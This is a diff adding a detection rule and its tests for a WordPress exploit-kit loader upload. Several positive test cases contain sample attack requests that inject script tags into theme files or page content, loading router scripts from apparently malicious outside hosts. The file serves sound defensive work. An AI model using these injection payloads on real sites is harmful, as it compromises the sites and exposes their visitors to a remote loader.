@@ -1,0 +1,96 @@
+name: WordPress iPhone loader 1000169003 - loader upload
+rule: alert http any any -> $HOME_NET any (msg:"CYFAR MALWARE WordPress iPhone exploit kit loader upload"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"/wp-"; http.request_body; content:"-router"; fast_pattern; pcre:"/js(?:\\?\/|%2F)(?:lp|pd)-router2?\.js(?:\?|%3F)v(?:=|%3D)\d/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/wordpress-iphone-exploit-kit-loader.md; classtype:web-application-attack; priority:1; sid:1000169003; rev:1; metadata:created_at 2026_12_26, updated_at 2026_12_26;)
+tests:
+- name: positive-lp-mount-theme-editor
+  expected_sids:
+  - 1000169003
+  request:
+    method: POST
+    uri: /wp-admin/theme-editor.php
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: nonce=0&action=update&file=footer.php&theme=twentytwentyone&newcontent=%3C%2Fhtml%3E%0A%3C%21--+lp-mount-v6+--%3E%0A%3Cscript%3E%28function%28%29%7B%0Avar+API%3D%22https%3A%2F%2Fb5ido-8qg3j96fsd1.lol%2Flp%22%3B%0Avar+ROUTER%3DAPI%2B%22%2Fjs%2Flp-router.js%3Fv%3D2026121101%22%3B%0A%7D%29%28%29%3B%3C%2Fscript%3E
+- name: positive-pd-mount-theme-editor
+  expected_sids:
+  - 1000169003
+  request:
+    method: POST
+    uri: /wp-admin/theme-editor.php
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: nonce=0&action=update&file=footer.php&theme=twentytwentyone&newcontent=%3C%21--+pd-mount+--%3E%0A%3Cscript%0A++src%3D%22https%3A%2F%2Fpdcore01.com%2Fjs%2Fpd-router.js%3Fv%3D2026121101%22%0A++data-channel-code%3D%22AG00042%22%0A++data-auto%3D%221%22%3E%3C%2Fscript%3E%0A%3C%21--+%2Fpd-mount+--%3E
+- name: positive-lp-mount-rest-json
+  expected_sids:
+  - 1000169003
+  request:
+    method: POST
+    uri: /wp-json/wp/v2/pages/12
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/json
+    body: '{"content": "<!-- lp-mount-v6 -->\n<script>(function(){\nvar API=\"https://b5ido-8qg3j96fsd1.lol/lp\";\nvar ROUTER=API+\"/js/lp-router.js?v=2026121101\";\n})();</script>"}'
+- name: negative-normal-theme-edit
+  expected_sids: []
+  request:
+    method: POST
+    uri: /wp-admin/theme-editor.php
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: nonce=0&action=update&file=footer.php&theme=twentytwentyone&newcontent=%3C%2Fbody%3E%3C%2Fhtml%3E
+- name: negative-post-that-names-the-files
+  expected_sids: []
+  request:
+    method: POST
+    uri: /wp-json/wp/v2/posts/9
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/json
+    body: '{"content": "Search your site for lp-router.js and pd-router.js."}'
+- name: negative-help-router-script
+  expected_sids: []
+  request:
+    method: POST
+    uri: /wp-json/wp/v2/posts/9
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/json
+    body: '{"content": "<script src=\"/js/help-router.js?v=3\" data-channel-code=\"x\"></script>"}'
+- name: positive-lp-mount-rest-json-escaped-slashes
+  expected_sids:
+  - 1000169003
+  request:
+    method: POST
+    uri: /wp-json/wp/v2/pages/12
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/json
+    body: '{"content":"<script src=\"https:\/\/example.org\/js\/lp-router.js?v=2026121101\"><\/script>"}'
+- name: positive-known-false-positive-post-that-quotes-the-code
+  expected_sids:
+  - 1000169003
+  request:
+    method: POST
+    uri: /wp-json/wp/v2/posts/9
+    host: example.com
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      Content-Type: application/json
+    body: '{"content": "<pre>var ROUTER=API+\"/js/lp-router.js?v=2026121101\";</pre>"}'
